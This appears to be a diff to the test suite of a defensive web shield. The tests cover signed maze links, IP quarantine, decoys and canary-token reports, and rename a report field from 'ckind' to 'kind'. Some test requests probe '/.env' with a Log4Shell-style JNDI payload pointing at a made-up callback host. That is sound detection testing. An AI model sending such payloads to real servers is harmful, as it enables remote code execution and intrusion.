@@ -285,6 +285,33 @@ test('another worker with the same seed answers the link while the quarantine it
   assert.equal(get(foreign, link), null);
 });
 
+test('a worker that holds no quarantine answers a link only when signature, address and age all fit; one alone is not enough', () => {
+  const b = engine();
+  const fresh = (over = {}) => `${b.prefix}${token(b.s, 1, 0, { t: V.wall, ...over })}`;
+  const none = () => assert.deepEqual([b.s.stats().maze.served, b.s.stats().quarantine.ips, b.s.stats().blocked], [0, 0, 0]);
+  // Signed here for this address a moment ago, but one character of the signature differs.
+  const good = fresh();
+  assert.equal(get(b.s, `${good.slice(0, -1)}${good.endsWith('0') ? '1' : '0'}`), null);
+  // Signed by an engine with another seed, for this address, a moment ago.
+  assert.equal(get(b.s, `${b.prefix}${token(new Shield({ seed: 'another-seed-0123456789abcdef' }), 1, 0, { t: V.wall })}`), null);
+  // A valid signature and a moment ago, but signed for another address.
+  assert.equal(get(b.s, fresh({ ip: OTHER })), null);
+  // A valid signature for this address, but older than a quarantine lasts (the link itself is good for a day).
+  assert.equal(get(b.s, fresh({ t: V.wall - 1800 })), null);
+  none();
+  // All three fit: a page. The links in it carry the time of the first one, so following them renews nothing.
+  const page = get(b.s, good);
+  assert.equal(page.status, 200);
+  const inner = linksIn(page.body, b.prefix).filter((l) => l !== good);
+  assert.ok(inner.length > 0);
+  b.t.ms += 2100;
+  assert.equal(get(b.s, inner[0]).status, 200);
+  b.t.wall = V.wall + 1800;
+  for (const l of inner) assert.equal(get(b.s, l), null);
+  assert.equal(b.s.stats().quarantine.ips, 0);
+  assert.equal(get(b.s, '/account'), null);
+});
+
 test('a decoy carries the link only for an address that is quarantined at that moment', () => {
   const { s, prefix } = engine();
   // 64 addresses of one /24 are quarantined; the 65th gets the decoy, is not quarantined, and gets no link.
@@ -874,7 +901,7 @@ test('reports: with the chain section, a returned canary says whom it was given 
     await settle();
     let trip = h.sent.filter((e) => e.kind === 'canary_trip').pop();
     assert.equal(trip.ip, OTHER);
-    assert.deepEqual([trip.detail.orig, trip.detail.ckind], [V.expect.orig, 'decoy']);
+    assert.deepEqual([trip.detail.orig, trip.detail.kind], [V.expect.orig, 'decoy']);
     // First form, handed out by another worker: no table, no mark — and no guess.
     const c1 = worker.mintCanary(IP, '/.env');
     get(s, '/api/x', '45.9.0.1', { headers: { authorization: `Bearer ${c1}` } });
@@ -882,17 +909,17 @@ test('reports: with the chain section, a returned canary says whom it was given 
     trip = h.sent.filter((e) => e.kind === 'canary_trip').pop();
     assert.equal(trip.ip, '45.9.0.1');
     assert.equal(trip.detail.orig, undefined);
-    assert.equal(trip.detail.ckind, undefined);
+    assert.equal(trip.detail.kind, undefined);
     // A canary that replaced a value in a response.
     get(s, '/api/x', '45.9.0.2', { headers: { 'x-api-key': s.mintCanary(IP, 'dlp') } });
     await settle();
     trip = h.sent.filter((e) => e.kind === 'canary_trip').pop();
-    assert.deepEqual([trip.detail.orig, trip.detail.ckind, trip.detail.kind], [V.expect.orig, 'dlp', 'dlp']);
+    assert.deepEqual([trip.detail.orig, trip.detail.kind], [V.expect.orig, 'dlp']);
     // A canary from a follow-up page.
     get(s, '/api/x', '45.9.0.3', { headers: { authorization: `Bearer ${V.expect.canary.second.maze}` } });
     await settle();
     trip = h.sent.filter((e) => e.kind === 'canary_trip').pop();
-    assert.deepEqual([trip.detail.orig, trip.detail.ckind], [V.expect.orig, 'maze']);
+    assert.deepEqual([trip.detail.orig, trip.detail.kind], [V.expect.orig, 'maze']);
     // In a URL, sent by a tool: reported, nobody quarantined. Sent by a browser: not reported.
     const before = s.stats().quarantine.ips;
     get(s, '/api/x', '45.9.0.4', { query: `k=${c2}` });
@@ -901,7 +928,7 @@ test('reports: with the chain section, a returned canary says whom it was given 
     await settle();
     const seen = h.sent.filter((e) => e.kind === 'canary_seen');
     assert.deepEqual(seen.map((e) => e.ip), ['45.9.0.4']);
-    assert.deepEqual([seen[0].detail.orig, seen[0].detail.ckind, seen[0].detail.where], [V.expect.orig, 'decoy', 'url']);
+    assert.deepEqual([seen[0].detail.orig, seen[0].detail.kind, seen[0].detail.where], [V.expect.orig, 'decoy', 'url']);
     assert.equal(s.stats().quarantine.ips, before);
     // The call-back host of an attack request, only where a rule acted.
     get(s, '/.env', '45.9.0.7', { query: 'x=${jndi:ldap://cb.zz-made-up.example/a}' });
@@ -930,7 +957,7 @@ test('reports: without the chain section, or with chain switched off, nothing of
       get(s, '/api/x', '45.9.0.4', { query: `k=${c}` });
       get(s, '/.env', '45.9.0.7', { query: 'x=${jndi:ldap://cb.zz-made-up.example/a}' });
       await settle();
-      for (const e of h.sent) { assert.equal(e.detail.orig, undefined); assert.equal(e.detail.ckind, undefined); assert.equal(e.detail.cb, undefined); }
+      for (const e of h.sent) { assert.equal(e.detail.orig, undefined); assert.equal(e.detail.cb, undefined); if (e.kind.startsWith('canary_')) assert.equal(e.detail.kind, undefined); }
       assert.equal(h.sent.filter((e) => e.kind === 'canary_seen').length, 0);
     } finally { h.restore(); }
   }
